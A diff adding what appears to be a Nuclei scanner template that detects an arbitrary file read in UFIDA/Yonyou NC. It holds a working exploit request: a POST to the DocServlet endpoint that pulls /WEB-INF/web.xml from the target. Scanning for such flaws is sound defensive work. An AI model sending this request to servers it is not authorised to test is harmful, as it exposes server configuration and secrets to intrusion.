@@ -1,0 +1,29 @@
+id: yonyou-nc-lfi
+info:
+  name: UFIDA NC - Arbitrary File Read
+  severity: high
+  tags:
+  - yonyou
+  - ufida
+  - lfi
+  - vuln
+requests:
+- raw:
+  - 'POST /service/~webrt/nc.uap.lfw.file.action.DocServlet HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    pageId=login&disp=/WEB-INF/web.xml
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(content_type, "application/xml")
+    - contains_all(body, "<web-app", "<?xml version")
+    condition: and
